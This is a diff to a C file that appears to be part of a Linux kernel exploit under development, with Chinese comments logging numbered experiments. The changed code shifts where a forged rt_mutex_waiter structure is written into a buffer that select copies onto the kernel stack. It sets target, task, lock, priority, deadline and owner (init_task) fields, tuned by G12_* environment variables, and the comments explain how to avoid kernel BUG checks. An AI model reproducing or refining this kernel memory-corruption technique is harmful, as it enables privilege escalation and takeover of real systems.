@@ -2462,11 +2462,16 @@ static void stamp_waiter(void)
                                                              * ★A472: nfds=128 ⇒ szf=16 ⇒ 仅覆盖 bits+0x00..0x30
                                                              *   = waiter.tree(pc/right/left) + pi_tree(pc/right)
                                                              *   ⇒ task@0x38 / lock@0x40 / prio@0x48 **保留内核原值** */
-        unsigned char *_fsraw = (unsigned char *)calloc(1, szf * 3 + 32);   /* ★A528: +32 左移窗口 */
+        unsigned char *_fsraw = (unsigned char *)calloc(1, szf * 3 + 512);   /* ★A542: +512，容纳 waiter 后移 0x80 后的字段 */
         unsigned char *fs = _fsraw ? _fsraw + 16 : NULL;
         /* ★A528: KP1924 证明内核的 rt_mutex_waiter 在 stack_fds+0x00（不是 +0x08），
          *   本代码所有字段偏移按 waiter=bits+0x08 写死 ⇒ 整体多 8 字节。
          *   G12_WAITER_REL=0 ⇒ 窗口左移 8 字节，令 fs+0x08 落在 bits+0x00。 */
+        /* ★A542: waiter 相对 stack_fds 的真实偏移 = 0x80（KP1933：毒值在 sb+0x3c68=fs+0x08，
+         * 而 pi_blocked_on 在 sb+0x3ce0 = stack_fds+0x80）⇒ 所有 waiter 字段要整体后移。
+         * G12_PS_WREL 默认 0x08（旧模型）；设 0x80 即新模型，需要 nfds ≥ 512 才能覆盖到。 */
+        long _wrel = getenv("G12_PS_WREL") ? atol(getenv("G12_PS_WREL")) : 0x08;
+        unsigned char *fw = fs + (_wrel - 0x08);   /* waiter + X  == fw + 0x08 + X */
         unsigned char *fsp = fs;   /* ★A528b: 传给内核的指针（写字段仍用 fs）
                                     * 内核从 fsp 起拷贝 ⇒ 字段 fs+X 落在栈上 (X-8) 处 */
         if (fs && getenv("G12_WAITER_REL") && atol(getenv("G12_WAITER_REL"))==0) fsp = fs + 8;
@@ -2496,33 +2501,33 @@ static void stamp_waiter(void)
                 fs ? 1 : 0, (unsigned long long)g_task, (unsigned long long)g_stack_base,
                 (unsigned long long)bits, (unsigned long long)waiter, (unsigned long long)lk); mark(_b); }
             if (fs) free(fs); g_w_stamped = 1; __sync_synchronize(); return; }
-        *(uint64_t *)(fs + 0x08) = (target - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);
-        *(uint64_t *)(fs + 0x10) = getenv("G12_PS_RIGHT_ABS")
+        *(uint64_t *)(fw + 0x08) = (target - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);
+        *(uint64_t *)(fw + 0x10) = getenv("G12_PS_RIGHT_ABS")
             ? (uint64_t)strtoull(getenv("G12_PS_RIGHT_ABS"), NULL, 0) : 0;   /* ★A539: 子节点哨兵 */
-        *(uint64_t *)(fs + 0x18) = getenv("G12_PS_LEFT_ABS")
+        *(uint64_t *)(fw + 0x18) = getenv("G12_PS_LEFT_ABS")
             ? (uint64_t)strtoull(getenv("G12_PS_LEFT_ABS"), NULL, 0) : 0;    /* ★A539: 子节点哨兵 */
-        *(uint64_t *)(fs + 0x20) = 0;                  /* pi_tree.pc    */
-        *(uint64_t *)(fs + 0x28) = 0;
-        *(uint64_t *)(fs + 0x30) = 0;
-        *(uint64_t *)(fs + 0x38) = (uint64_t)g_task;   /* waiter.task   */
-        *(uint64_t *)(fs + 0x40) = getenv("G12_PS_LK_SENTINEL")   /* ★A503: 路径哨兵 */
+        *(uint64_t *)(fw + 0x20) = 0;                  /* pi_tree.pc    */
+        *(uint64_t *)(fw + 0x28) = 0;
+        *(uint64_t *)(fw + 0x30) = 0;
+        *(uint64_t *)(fw + 0x38) = (uint64_t)g_task;   /* waiter.task   */
+        *(uint64_t *)(fw + 0x40) = getenv("G12_PS_LK_SENTINEL")   /* ★A503: 路径哨兵 */
             ? (uint64_t)strtoull(getenv("G12_PS_LK_SENTINEL"), NULL, 0)
             : lk;   /* waiter.lock = mirror */
-        *(uint32_t *)(fs + 0x48) = (uint32_t)(getenv("G12_PS_PRIO") ? atoi(getenv("G12_PS_PRIO")) : 120);
+        *(uint32_t *)(fw + 0x48) = (uint32_t)(getenv("G12_PS_PRIO") ? atoi(getenv("G12_PS_PRIO")) : 120);
         /* ★A511: 必须等于 task->prio（普通进程 120），否则 +0x174 的 b.ne 会绕过 +0x198 的 w28 清零 ⇒ 必 BUG */
-        *(uint64_t *)(fs + 0x50) = getenv("G12_PS_DL")
+        *(uint64_t *)(fw + 0x50) = getenv("G12_PS_DL")
             ? (uint64_t)strtoull(getenv("G12_PS_DL"), NULL, 0)
             : 0x1234567800000000ULL;   /* ★A508: 低32位=wait_lock.val=0(trylock 成功)，
                                         *   高32位!=0 使 deadline 与 task->dl.deadline 不等 ⇒ w28=0 */
-        *(uint64_t *)(fs + 0x58) = 0;                  /* mirror.wait_lock */
+        *(uint64_t *)(fw + 0x58) = 0;                  /* mirror.wait_lock */
         /* ★A501: 第三块（fs+0x50..0x78）= exp 位图，do_select 会消费其中每个置位 bit.
          * 指针值会点亮大量 bit ⇒ 在 select 内部出事。故第三块必须全 0。 */
-        *(uint64_t *)(fs + 0x58) = 0;
-        *(uint64_t *)(fs + 0x60) = 0;
-        *(uint64_t *)(fs + 0x68) = getenv("G12_PS_LM_SENTINEL")
+        *(uint64_t *)(fw + 0x58) = 0;
+        *(uint64_t *)(fw + 0x60) = 0;
+        *(uint64_t *)(fw + 0x68) = getenv("G12_PS_LM_SENTINEL")
             ? (uint64_t)strtoull(getenv("G12_PS_LM_SENTINEL"), NULL, 0)
             : waiter;   /* ★A508: leftmost=waiter（requeue 需要 waiter==top_waiter） */
-        *(uint64_t *)(fs + 0x70) = getenv("G12_PS_OWNER_INIT")     /* ★A515: owner=init_task（>1 且 pi_blocked_on=0） */
+        *(uint64_t *)(fw + 0x70) = getenv("G12_PS_OWNER_INIT")     /* ★A515: owner=init_task（>1 且 pi_blocked_on=0） */
             ? (uint64_t)(g_text + OFF_INIT_TASK)
             : getenv("G12_PS_OWNER_ABS")     /* ★A497: 哨兵实验 */
             ? (uint64_t)strtoull(getenv("G12_PS_OWNER_ABS"), NULL, 0)
